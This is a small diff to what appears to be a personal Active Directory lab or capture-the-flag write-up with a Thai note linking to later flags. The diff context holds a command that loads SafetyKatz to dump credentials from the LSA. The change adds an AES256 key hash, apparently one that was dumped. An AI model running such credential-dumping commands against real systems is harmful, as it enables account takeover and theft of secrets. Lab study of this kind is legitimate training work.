@@ -70,8 +70,8 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-
 ```
 ![[Pasted image 20260824230621.png]]
 
-```
-
+```powe
+154cb6624b1d859f7080a6615adc488f09f92843879b3d914cbcb5a8c3cda848 #AES256
 ```
 
 เป็นที่มาของ [[Flag 11-17]]
